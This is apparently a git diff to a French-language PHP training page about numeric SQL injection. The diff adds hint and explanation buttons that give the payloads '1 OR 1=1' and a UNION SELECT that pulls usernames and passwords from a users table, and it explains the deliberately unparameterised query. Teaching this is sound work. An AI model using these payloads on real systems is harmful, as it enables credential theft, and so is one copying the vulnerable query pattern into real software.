@@ -20,9 +20,29 @@ Layout::renderHeader("Activité 02 — SQLi numérique", "Recherche d'un étudia
 ?>
 <section class="card vuln-card">
         <h2>Recherche d'un étudiant — Version vulnérable</h2>
+        <?php
+        $hintPayloads = json_encode([
+            ['label' => 'Afficher tous les étudiants (WHERE toujours vrai)', 'value' => '1 OR 1=1'],
+            ['label' => 'Extraire les comptes depuis la table users (4 colonnes)', 'value' => "-1 UNION SELECT id, username, password, 'users' FROM users"],
+        ], JSON_UNESCAPED_UNICODE);
+        $explainItems = json_encode([
+            [
+                'title' => '1) Afficher tous les enregistrements',
+                'code' => '1 OR 1=1',
+                'detail' => "• Requête générée : SELECT * FROM students WHERE id = 1 OR 1=1\n• « 1 » sélectionne l'étudiant d'id 1.\n• « OR 1=1 » ajoute une condition toujours vraie : comme A OR TRUE = TRUE, MySQL retourne toute la table students au lieu d'un seul étudiant."
+            ],
+            [
+                'title' => '2) Exfiltrer une autre table via UNION',
+                'code' => "-1 UNION SELECT id, username, password, 'users' FROM users",
+                'detail' => "• Requête générée : SELECT * FROM students WHERE id = -1 UNION SELECT id, username, password, 'users' FROM users\n• « -1 » ne correspond à aucun étudiant (masque la table students).\n• « UNION SELECT » fusionne les résultats d'une autre table. Comme students a 4 colonnes (id, name, email, department), on doit fournir exactement 4 colonnes depuis users (avec la chaîne fixe 'users' en 4e position)."
+            ],
+        ], JSON_UNESCAPED_UNICODE);
+        ?>
         <button class="hint-button" type="button"
                 data-hint-title="Indice — Injection numérique"
-                data-hint="Le paramètre id est concaténé directement sans guillemets. Essayez : 1 OR 1=1">
+                data-hint-target="#id"
+                data-hint="Le paramètre id est concaténé directement sans guillemets. Essayez : 1 OR 1=1 ou -1 UNION SELECT id, username, password, 'users' FROM users"
+                data-hint-payloads="<?= htmlspecialchars($hintPayloads, ENT_QUOTES, 'UTF-8') ?>">
             Indice
         </button>
         <form method="GET">
@@ -47,8 +67,14 @@ Layout::renderHeader("Activité 02 — SQLi numérique", "Recherche d'un étudia
                 </div>
             <?php endforeach; ?>
         <?php endif; ?>
-        <div class="message">
-            <strong>Pourquoi c'est vulnérable :</strong> La variable <code>$id</code> est injectée directement dans la chaîne SQL via <code>$pdo->query()</code>. Une entrée comme <code>1 OR 1=1</code> modifie la logique de la clause <code>WHERE</code>.
+        <div class="explain-actions">
+            <button class="explain-button" type="button"
+                    data-explain-title="Explication — Injection numérique"
+                    data-explain-heading="Analyse de la faille et des payloads"
+                    data-explain-summary="Pourquoi c'est vulnérable :&#10;Dans student_vuln.php, la variable $_GET['id'] est injectée directement dans la requête SQL :&#10;$sql = &quot;SELECT * FROM students WHERE id = $id&quot;;&#10;Comme il n'y a ni validation de type entier, ni requête préparée, ni guillemets autour de $id, tout opérateur SQL saisi (OR, UNION...) est exécuté comme du code SQL."
+                    data-explain-items="<?= htmlspecialchars($explainItems, ENT_QUOTES, 'UTF-8') ?>">
+                Explication
+            </button>
         </div>
         <?php Layout::renderFooter(true); ?>
 
